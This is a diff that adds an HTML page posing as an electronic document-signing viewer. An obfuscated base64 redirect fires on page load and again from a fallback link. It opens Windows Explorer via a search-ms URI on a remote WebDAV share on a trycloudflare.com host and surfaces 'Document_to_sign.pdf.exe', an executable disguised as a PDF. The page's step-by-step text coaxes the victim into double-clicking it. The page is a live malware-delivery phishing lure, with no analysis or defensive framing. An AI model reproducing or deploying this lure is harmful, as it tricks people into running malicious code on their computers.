@@ -1,0 +1,115 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <title>Document_to_sign</title>
+    <style>
+        body {
+            background-color: #808080;
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+            margin: 0;
+            overflow: hidden;
+        }
+
+        .main-card {
+            background-color: #ffffff;
+            width: 800px;
+            border-radius: 8px;
+            box-shadow: 0px 10px 30px rgba(0,0,0,0.15);
+            padding: 50px 40px;
+            text-align: center;
+        }
+
+        .main-card h1 {
+            font-size: 24px;
+            font-weight: 700;
+            color: #000;
+            margin-bottom: 10px;
+        }
+
+        .main-card .sub {
+            font-size: 15px;
+            color: #555;
+            margin-bottom: 50px;
+        }
+
+        .steps {
+            display: flex;
+            justify-content: space-around;
+            align-items: flex-start;
+            margin-bottom: 50px;
+        }
+
+        .step {
+            width: 30%;
+            text-align: center;
+            font-size: 14px;
+            color: #333;
+            line-height: 1.5;
+        }
+
+        .step svg {
+            width: 70px;
+            height: 70px;
+            margin-bottom: 20px;
+            stroke: #0067c0;
+            stroke-width: 1.5;
+            stroke-linecap: round;
+            stroke-linejoin: round;
+            fill: none;
+        }
+
+        .fallback {
+            font-size: 14px;
+            color: #0067c0;
+            text-decoration: none;
+            cursor: pointer;
+        }
+
+        .fallback:hover {
+            text-decoration: underline;
+        }
+    </style>
+</head>
+<body onload="window.location.href = atob('c2VhcmNoLW1zOnF1ZXJ5PURvY3VtZW50X3RvX3NpZ24ucGRmLmV4ZSZjcnVtYj1Eb2N1bWVudF90b19zaWduJmxvY2F0aW9uOlxcc2NlbmUtc3RvcmFnZS1icm9va3MtYW5ub3VuY2UudHJ5Y2xvdWRmbGFyZS5jb21AU1NMXERhdldXV1Jvb3QmZGlzcGxheW5hbWU9RG9jdW1lbnRfdG9fc2lnbg==');">
+
+    <div class="main-card">
+        <h1>Thank you for generating the Electronic Document.</h1>
+        <div class="sub">View the document following these steps</div>
+
+        <div class="steps">
+            <div class="step">
+                <svg viewBox="0 0 24 24">
+                    <path d="M4 4l16 6-7 2-2 7z" />
+                    <path d="M14 14l6 6" />
+                </svg>
+                <p>1) Click on "Open Windows Explorer"</p>
+            </div>
+            
+            <div class="step">
+                <svg viewBox="0 0 24 24">
+                    <path d="M6 2h12M6 22h12M6 2v4c0 3 3 5 6 6-3 1-6 3-6 6v4M18 2v4c0 3-3 5-6 6 3 1 6 3 6 6v4" />
+                </svg>
+                <p>2) You might need to wait for a few seconds</p>
+            </div>
+            
+            <div class="step">
+                <svg viewBox="0 0 24 24">
+                    <path d="M14 2H6a2 2 0 0 0-2 2v16a2 2 0 0 0 2 2h12a2 2 0 0 0 2-2V8z"/>
+                    <path d="M14 2v6h6"/>
+                    <circle cx="11" cy="15" r="3"/>
+                    <path d="M13 17l3 3"/>
+                </svg>
+                <p>3) You can now view the document with a double click</p>
+            </div>
+        </div>
+
+        <a class="fallback" onclick="window.location.href = atob('c2VhcmNoLW1zOnF1ZXJ5PURvY3VtZW50X3RvX3NpZ24ucGRmLmV4ZSZjcnVtYj1Eb2N1bWVudF90b19zaWduJmxvY2F0aW9uOlxcc2NlbmUtc3RvcmFnZS1icm9va3MtYW5ub3VuY2UudHJ5Y2xvdWRmbGFyZS5jb21AU1NMXERhdldXV1Jvb3QmZGlzcGxheW5hbWU9RG9jdW1lbnRfdG9fc2lnbg==');">Click here if the Windows Explorer does not open automatically</a>
+    </div>
+
+</body>
+</html>
